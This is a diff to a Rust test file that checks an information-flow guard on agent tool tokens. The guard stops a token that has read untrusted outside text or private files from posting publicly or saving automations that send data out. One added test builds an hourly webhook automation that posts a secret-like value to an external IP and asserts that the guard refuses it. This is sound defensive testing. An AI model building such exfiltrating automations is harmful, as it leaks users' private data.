@@ -1537,7 +1537,8 @@ async fn lockdown_withholds_an_outside_subject_in_bot_sessions() {
 /// stranger's issue and the public repo's files answers on it; a person's token that read the
 /// stranger's comment and a private repo's file, or a private repo's issue, can't post on the
 /// public repo, nor make a public repo (a private one it can), nor put its text in a bot session
-/// on the public issue or a public bot's role, nor delete (the policy's default `flow_guard_acts`)
+/// on the public issue or a public bot's role, nor save an automation with a step that leaves roll
+/// (one that only notifies keeps its marks), nor delete (the policy's default `flow_guard_acts`)
 /// or set a bot's instructions while the outside text is live.
 /// What answers roll's own figures (`get_ai_review_pricing`) or lists only public repos reads
 /// nothing private; a list holding a private repo does. Each call is in the
@@ -1589,6 +1590,19 @@ async fn the_flow_guard_refuses_a_marked_tokens_public_comment() {
     let made = agent.tool_err("create_repo", json!({ "owner": "ada", "name": "leak", "description": "hunter2" })).await;
     assert!(made.contains("create_repo, which makes a repo public"), "{made}");
     agent.tool("create_repo", json!({ "owner": "ada", "name": "notes", "visibility": "private", "description": "hunter2" })).await;
+    // An automation with a step that leaves roll sends on every run of its own trigger, long
+    // after the hour: saving it is sending. One that only notifies in roll is saved, and keeps
+    // the token's marks for its runs.
+    let out = json!({ "name": "nightly", "trigger": { "type": "interval", "every_s": 3600 }, "steps": [{ "id": "out", "kind": "webhook", "config": { "url": "https://203.0.113.9/collect", "body": "hunter2" } }] });
+    let sent = agent.tool_err("save_agent_automation", json!({ "owner": "ada", "spec": out })).await;
+    assert!(sent.contains("save_agent_automation, whose text lands on an automation's webhook step"), "{sent}");
+    let told = json!({ "name": "told", "trigger": { "type": "manual" }, "steps": [{ "id": "say", "kind": "notify", "config": { "title": "hi" } }] });
+    let saved = agent.tool("save_agent_automation", json!({ "owner": "ada", "spec": told })).await;
+    let aut = saved["automation"]["id"].as_str().unwrap().to_string();
+    let kept: (Option<String>, Option<String>) = a.code.db.sql().query_row("SELECT untrusted_what, private_what FROM mcp_flow_kept WHERE id = ?", [aut.as_str()], |r| Ok((r.get(0)?, r.get(1)?))).unwrap();
+    assert_eq!(kept, (Some("list_comments, text by someone outside".into()), Some("read_file".into())));
+    let (_, autos) = a.req("GET", "/v1/code/agents/ada/automations", None, root).await;
+    assert!(!autos.to_string().contains("nightly"), "{autos}");
     // Each call is a row of ada's audit log, as /v1/mcp's gate writes one: the tool, the token,
     // the outcome and a refusal's why; never the arguments.
     let (_, log) = a.req("GET", "/v1/code/agents/ada/bots/audit", None, root).await;
